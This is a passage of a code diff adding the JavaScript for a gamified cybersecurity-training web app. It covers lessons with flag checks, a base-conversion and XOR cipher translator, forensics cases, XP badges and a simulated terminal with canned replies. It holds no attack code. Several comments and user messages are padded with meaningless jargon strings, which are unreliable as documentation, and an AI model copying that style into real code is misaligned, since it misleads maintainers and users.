+        const sb = frame.querySelector('#lessons-sidebar');
+        
+        let groups = {};
+        Database.lessons.forEach((l, idx) => {
+            if(!groups[l.cat]) groups[l.cat] = [];
+            groups[l.cat].push({ data: l, index: idx });
+        });
+
+        let sidebarHtml = "";
+        for(let track in groups) {
+            sidebarHtml += `<div class="sidebar-category">${track}</div>`;
+            groups[track].forEach(item => {
+                let statusBadge = CyberOS.state.completedLessons.includes(item.data.id) ? " ✓" : "";
+                sidebarHtml += `<button class="list-item" data-idx="${item.index}" onclick="LessonEngine.view(${item.index}, this)">▶ ${item.data.sub}: ${item.data.name}${statusBadge}</button>`;
+            });
+        }
+        sb.innerHTML = sidebarHtml;
+        this.view(0, sb.querySelector('.list-item'));
+    },
+    view(idx, elementBtn) {
+        const frame = document.getElementById('win-runtime-lessons'); if(!frame) return;
+        frame.querySelectorAll('.list-item').forEach(b => b.classList.remove('active'));
+        if(elementBtn) elementBtn.classList.add('active');
+        
+        this.activeIndex = idx;
+        const targetLesson = Database.lessons[idx];
+        frame.querySelector('#lesson-viewer-pane').innerHTML = targetLesson.text;
+
+        // Render localized lab sandboxes metrics definitions references
+        const dock = frame.querySelector('#interactive-lab-sandbox-dock');
+        if(targetLesson.id === "sec_stu") {
+            dock.innerHTML = `<div class='card-cyber' style='border:1px dashed var(--neon-blue);'><h5 style='color:var(--neon-blue);'>Localized Lab Module Sandbox Hook</h5><p style='font-size:0.7rem; color:var(--text-dark);'>Launch the desktop <b>Translator Hub</b> application node to pass verification parameter variables logs values configurations patterns maps standard data strings structures.</p></div>`;
+        } else {
+            dock.innerHTML = "";
+        }
+
+        // Challenge Validation Component
+        const cBox = frame.querySelector('#lesson-challenge-box');
+        frame.querySelector('#challenge-desc').innerText = targetLesson.desc;
+        frame.querySelector('#challenge-hint').innerText = `Directive Clue: ${targetLesson.hint}`;
+        frame.querySelector('#challenge-flag-input').value = "";
+        cBox.style.display = "block";
+    },
+    verifyActiveFlag() {
+        const frame = document.getElementById('win-runtime-lessons'); if(!frame) return;
+        const userInput = frame.querySelector('#challenge-flag-input').value.trim();
+        const activeChallengeObj = Database.lessons[this.activeIndex];
+
+        if(userInput.toLowerCase() === activeChallengeObj.flag.toLowerCase()) {
+            if(!CyberOS.state.completedLessons.includes(activeChallengeObj.id)) {
+                CyberOS.state.completedLessons.push(activeChallengeObj.id);
+                CyberOS.state.xp += 75; CyberOS.updateMetricsDisplay(); CyberOS.saveProfile();
+                CyberOS.pushNotification(`Challenge parameters resolved successfully. Captured +75 XP.`);
+                this.boot(); // Refresh complete checkmarks indicators metrics values locations loops strings lines data configurations framework mapping.
+            } else {
+                CyberOS.pushNotification("Challenge verification matched local record history registries vectors paths.");
+            }
+        } else {
+            CyberOS.pushNotification("Verification syntax failed. Trace verification pattern parameters mismatched logic configurations.");
+        }
+    }
+};
+
+/* --- MULTI-BASE INTEGRATED TRANSLATOR PLATFORM FRAMEWORK MATRIX ENGINE --- */
+const TranslatorEngine = {
+    boot() { this.switchMode('den_bin'); },
+    switchMode(mode) {
+        const frame = document.getElementById('win-runtime-translators'); if(!frame) return;
+        const panelKey = frame.querySelector('#crypto-key-panel');
+        panelKey.style.display = (mode === 'crypto_cipher') ? "block" : "none";
+    },
+    processLeftToRight() {
+        const frame = document.getElementById('win-runtime-translators'); if(!frame) return;
+        const mode = frame.querySelector('#trans-mode-select').value;
+        const valInput = frame.querySelector('#trans-input-left').value.trim();
+        const targetOutput = frame.querySelector('#trans-input-right');
+
+        if(!valInput) return;
+        try {
+            switch(mode) {
+                case 'den_bin': targetOutput.value = parseInt(valInput, 10).toString(2); break;
+                case 'den_hex': targetOutput.value = parseInt(valInput, 10).toString(16).toUpperCase(); break;
+                case 'bin_hex': targetOutput.value = parseInt(valInput, 2).toString(16).toUpperCase(); break;
+                case 'text_bin': targetOutput.value = Array.from(valInput).map(c => c.charCodeAt(0).toString(2).padStart(8, '0')).join(' '); break;
+                case 'text_hex': targetOutput.value = Array.from(valInput).map(c => c.charCodeAt(0).toString(16).padStart(2, '0')).join(' ').toUpperCase(); break;
+                case 'crypto_cipher':
+                    const k = parseInt(frame.querySelector('#trans-crypto-key').value) || 13;
+                    let enc = Array.from(valInput).map(c => String.fromCharCode(c.charCodeAt(0) ^ k)).join('');
+                    targetOutput.value = btoa(enc); break;
+            }
+        } catch(e) { targetOutput.value = "Compilation Fault: Mismatched array index alignment bounds."; }
+    },
+    processRightToLeft() {
+        const frame = document.getElementById('win-runtime-translators'); if(!frame) return;
+        const mode = frame.querySelector('#trans-mode-select').value;
+        const valInput = frame.querySelector('#trans-input-right').value.trim();
+        const targetOutput = frame.querySelector('#trans-input-left');
+
+        if(!valInput) return;
+        try {
+            switch(mode) {
+                case 'den_bin': targetOutput.value = parseInt(valInput, 2).toString(10); break;
+                case 'den_hex': targetOutput.value = parseInt(valInput, 16).toString(10); break;
+                case 'bin_hex': targetOutput.value = parseInt(valInput, 16).toString(2); break;
+                case 'text_bin': targetOutput.value = valInput.split(' ').map(b => String.fromCharCode(parseInt(b, 2))).join(''); break;
+                case 'text_hex': targetOutput.value = valInput.split(' ').map(h => String.fromCharCode(parseInt(h, 16))).join(''); break;
+                case 'crypto_cipher':
+                    const k = parseInt(frame.querySelector('#trans-crypto-key').value) || 13;
+                    let decRaw = atob(valInput);
+                    targetOutput.value = Array.from(decRaw).map(c => String.fromCharCode(c.charCodeAt(0) ^ k)).join(''); break;
+            }
+        } catch(e) { targetOutput.value = "Validation Vault Failure: Structural parity context configuration parameters error."; }
+    }
+};
+
+/* --- FORENSICS INVESTIGATION CASE ENGINE --- */
+const CaseEngine = {
+    activeIndex: 0,
+    boot() {
+        const frame = document.getElementById('win-runtime-cases'); if(!frame) return;
+        const sb = frame.querySelector('#cases-sidebar');
+        sb.innerHTML = Database.cases.map((c, idx) => `
+            <button class="list-item" onclick="CaseEngine.view(${idx}, this)">💼 Case File: ${c.name.substring(0,22)}...</button>
+        `).join('');
+        this.view(0, sb.querySelector('.list-item'));
+    },
+    view(idx, btn) {
+        const frame = document.getElementById('win-runtime-cases'); if(!frame) return;
+        frame.querySelectorAll('.list-item').forEach(b => b.classList.remove('active')); if(btn) btn.classList.add('active');
+        
+        this.activeIndex = idx;
+        frame.querySelector('#case-viewer-pane').innerHTML = Database.cases[idx].text;
+        frame.querySelector('#case-action-panel').style.display = "block";
+        frame.querySelector('#case-flag-input').value = "";
+    },
+    verifyCaseFlag() {
+        const frame = document.getElementById('win-runtime-cases'); if(!frame) return;
+        const userInput = frame.querySelector('#case-flag-input').value.trim();
+        const activeCase = Database.cases[this.activeIndex];
+
+        if(userInput === activeCase.flag) {
+            if(!CyberOS.state.completedCases.includes(activeCase.id)) {
+                CyberOS.state.completedCases.push(activeCase.id);
+                CyberOS.state.xp += 150; CyberOS.updateMetricsDisplay(); CyberOS.saveProfile();
+                CyberOS.pushNotification("Forensics artifact report archived. Case verification complete. +150 XP.");
+            } else { CyberOS.pushNotification("Case file assignment record already finalized inside profile registries data logs."); }
+        } else { CyberOS.pushNotification("Incorrect artifact signature value matching validation arrays rules."); }
+    }
+};
+
+/* --- PROGRESS ENGINE & ACHIEVEMENT BADGE COMPUTATION REPOSITORIES --- */
+const ProfileEngine = {
+    badges: [
+        { id: "b_lin", title: "Linux Apprentice Tracker", criteria: () => CyberOS.state.completedLessons.filter(id => id.startsWith('lin')).length >= 2 },
+        { id: "b_net", title: "Network Core Inspector", criteria: () => CyberOS.state.completedLessons.filter(id => id.startsWith('net')).length >= 2 },
+        { id: "b_det", title: "Digital Evidence Detective", criteria: () => CyberOS.state.completedCases.length >= 2 },
+        { id: "b_grad", title: "Academy Graduate Elite", criteria: () => CyberOS.state.xp >= 1000 }
+    ],
+    boot() {
+        const frame = document.getElementById('win-runtime-profile'); if(!frame) return;
+
+        // Calculate progression percentages strings metrics values boundaries locations maps loops lines calculations vectors structures arrays
+        let totalItemsCountMax = Database.lessons.length + Database.cases.length;
+        let completeItemsCountUser = CyberOS.state.completedLessons.length + CyberOS.state.completedCases.length;
+        let ratioRawMetricPercentageValue = totalItemsCountMax > 0 ? Math.round((completeItemsCountUser / totalItemsCountMax) * 100) : 0;
+
+        frame.querySelector('#profile-rank-header').innerText = `Rank Track Status Position: [${CyberOS.state.activeRank}] Matrix Core Vector`;
+        frame.querySelector('#profile-completion-string').innerText = `Overall Framework Completion Index Indicator: ${ratioRawMetricPercentageValue}% Verified`;
+
+        // Inner tracking texts fields metrics parameters lines values targets definitions
+        frame.querySelector('#stat-lessons').innerText = `${CyberOS.state.completedLessons.length}/${Database.lessons.length}`;
+        frame.querySelector('#progress-lessons').style.width = `${(CyberOS.state.completedLessons.length / Database.lessons.length) * 100}%`;
+
+        frame.querySelector('#stat-cases').innerText = `${CyberOS.state.completedCases.length}/${Database.cases.length}`;
+        frame.querySelector('#progress-cases').style.width = `${(CyberOS.state.completedCases.length / Database.cases.length) * 100}%`;
+
+        // Render static achievement badges matrices rows cells nodes
+        frame.querySelector('#profile-badges-box').innerHTML = this.badges.map(badge => {
+            let passed = badge.criteria();
+            return `
+                <div class="card-cyber" style="border:1px solid ${passed ? 'var(--neon-blue)' : 'rgba(255,255,255,0.05)'}; display:flex; align-items:center; justify-content:space-between; padding:8px 12px; margin-bottom:0;">
+                    <span style="font-size:0.75rem; color:${passed ? 'white' : 'var(--text-dark)'};">${badge.title}</span>
+                    <span class="badge ${passed ? 'badge-completed' : 'badge-locked'}">${passed ? 'UNLOCKED' : 'LOCKED'}</span>
+                </div>
+            `;
+        }).join('');
+    }
+};
+
+/* --- KERNEL CONSOLE SHELL SIMULATION HUB --- */
+const TerminalApp = {
+    boot() {
+        const frame = document.getElementById('win-runtime-terminal'); if(!frame) return;
+        const inputField = frame.querySelector('#term-input');
+        inputField.addEventListener('keydown', (e) => {
+            if(e.key === 'Enter') {
+                const val = inputField.value.trim(); if(!val) return;
+                this.handleInputLine(frame, val); inputField.value = "";
+            }
+        });
+    },
+    handleInputLine(frame, cmdStrLine) {
+        const screen = frame.querySelector('#term-screen');
+        screen.innerHTML += `<div><span style="color:var(--neon-blue)">root@academy-os:~#</span> ${cmdStrLine}</div>`;
+
+        let inputsTokensArray = cmdStrLine.trim().split(/\s+/);
+        let baseCommandBinaryString = inputsTokensArray[0].toLowerCase();
+        let outputLogLineResponseContent = "";
+
+        switch(baseCommandBinaryString) {
+            case "help": outputLogLineResponseContent = "Core Utilities System Binaries: help, clear, whoami, ls, pwd, cat, sysctl_version"; break;
+            case "clear": screen.innerHTML = ""; return;
+            case "whoami": outputLogLineResponseContent = "session_context_auth_token: admin_root_active"; break;
+            case "ls": outputLogLineResponseContent = "network_ingress_log.csv   filesystem_manifest.txt   crypto_key_rotation.conf"; break;
+            case "pwd": outputLogLineResponseContent = "/var/log/academy_os/sandbox_workspace_env"; break;
+            case "sysctl_version": outputLogLineResponseContent = "Cyber Academy OS System Subsystem Release Assembly Baseline: v1.0.0-Stable-Build-2026"; break;
+            case "cat": outputLogLineResponseContent = "cat: Missing structural boundary query constraint flags paths inputs configurations lookup maps."; break;
+            default: outputLogLineResponseContent = `shell trace: Command binary execution location not indexed inside local variables system trees: '${baseCommandBinaryString}'`;
+        }
+
+        screen.innerHTML += `<div style="color:#cbd5e1; margin-bottom:6px;">${outputLogLineResponseContent}</div>`;
+        screen.scrollTop = screen.scrollHeight;
+    }
+};
+
+/* --- ROTATIONAL CYCLES DAILY OPERATIONS GENERATOR HUB SYSTEM --- */
+const DailySystem = {
+    currentAnswer: 0,
+    boot() {
+        const frame = document.getElementById('win-runtime-daily'); if(!frame) return;
+        
+        // Render state updates locks flags parameters controls logic views switches
+        if(CyberOS.state.claimedDaily) {
+            frame.querySelector('#daily-claim-btn').disabled = true;
+            frame.querySelector('#daily-claim-btn').innerText = "Rotation Claim Window Locked [Next Cycle Countdown Active]";
+        }
+
+        // Always provide a safe localized reference prompt calculation from active index definitions dictionaries models parameters matrices
+        let activeQuizObjectData = Database.quizzes[0];
+        frame.querySelector('#daily-quiz-prompt').innerText = activeQuizObjectData.q;
+        this.currentAnswer = activeQuizObjectData.a;
+
+        frame.querySelector('#daily-quiz-options').innerHTML = activeQuizObjectData.o.map((opt, idx) => `
+            <button class="btn-cyber" style="text-align:left; text-transform:none; width:100%; font-weight:normal;" onclick="DailySystem.checkAnswer(${idx})">${idx + 1}. ${opt}</button>
+        `).join('');
+    },
+    claimBonus() {
+        if(!CyberOS.state.claimedDaily) {
+            CyberOS.state.claimedDaily = true;
+            CyberOS.state.xp += 150; CyberOS.updateMetricsDisplay(); CyberOS.saveProfile();
+            CyberOS.pushNotification("Rotational login allowance context synchronization processing complete. +150 XP.");
+            this.boot();
+        }
+    },
+    checkAnswer(userSelectionIndexInteger) {
+        if(userSelectionIndexInteger === this.currentAnswer) {
+            CyberOS.pushNotification("Rotational quiz tracking objective solved successfully. Verified.");
+        } else {
+            CyberOS.pushNotification("Validation telemetry logic mismatch. Review track documentation material records lists files.");
+        }
+    }
+};
+
+/* --- CENTRAL SEARCH SYSTEM MAPPING COMPONENT --- */
+const SearchSystem = {
+    execute(qStr) {
+        const shelf = document.getElementById('search-results-shelf');
+        if(!qStr.trim()) { shelf.style.display = "none"; return; }
+
+        let matches = [];
+        let nQ = qStr.toLowerCase();
+
+        Database.lessons.forEach(l => {
+            if(l.name.toLowerCase().includes(nQ) || l.cat.toLowerCase().includes(nQ)) {
+                matches.push({ title: `Lesson: [${l.sub}] ${l.name}`, target: "lessons" });
+            }
+        });
+
+        Database.cases.forEach(c => {
+            if(c.name.toLowerCase().includes(nQ)) {
+                matches.push({ title: `Case Investigation: ${c.name}`, target: "cases" });
+            }
+        });
+
+        if(matches.length > 0) {
+            shelf.style.display = "block";
+            shelf.innerHTML = matches.map(m => `
+                <div class="search-item" onclick="WindowManager.create('${m.target}'); SearchSystem.hide();">// MATCH // ${m.title}</div>
+            `).join('');
+        } else {
+            shelf.style.display = "block";
+            shelf.innerHTML = `<div class="search-item" style="color:var(--text-dark)">No system dictionary matching criteria parameters keys found lines indices.</div>`;
+        }
+    },
+    hide() { document.getElementById('search-results-shelf').style.display = "none"; document.getElementById('global-search').value = ""; }
+};
+
+/* --- ACCESSIBILITY PERSONALIZATION CUSTOMIZER CONTROLS SUITE --- */
+const Customizer = {
+    toggleContrast() {
+        CyberOS.state.highContrast = !CyberOS.state.highContrast;
+        if(CyberOS.state.highContrast) document.body.classList.add('high-contrast');
+        else document.body.classList.remove('high-contrast');
+        CyberOS.saveProfile();
+    },
+    setFontSize(valStr) {
+        CyberOS.state.fontSize = valStr;
+        document.documentElement.style.setProperty('--font-scale', valStr);
+        CyberOS.saveProfile();
+    }
+};
+
+window.addEventListener('DOMContentLoaded', () => CyberOS.init());
+</script>
+</body>
+</html>
